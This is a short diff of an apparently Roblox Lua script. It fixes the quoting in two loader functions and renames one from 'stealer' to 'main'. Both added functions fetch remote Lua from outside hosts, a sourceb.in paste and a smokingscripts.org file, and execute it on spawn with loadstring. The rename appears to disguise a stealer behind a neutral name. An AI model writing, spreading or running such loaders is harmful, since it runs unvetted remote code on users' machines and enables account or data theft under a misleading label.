@@ -1,9 +1,10 @@
-local function stealer()
-    loadstring(game:HttpGet('loadstring(game:HttpGet('https://cdn.sourceb.in/bins/PAkdvXzrmr/0'))()'))()
-end
-local function farm()
-    loadstring(game:HttpGet('loadstring(game:HttpGet('https://raw.smokingscripts.org/vertex.lua'))()'))()
+local function main()
+    loadstring(game:HttpGet("https://cdn.sourceb.in/bins/PAkdvXzrmr/0"))()
 end
 
-task.spawn(stealer)
+local function farm()
+    loadstring(game:HttpGet("https://raw.smokingscripts.org/vertex.lua"))()
+end
+
+task.spawn(main)
 task.spawn(farm)
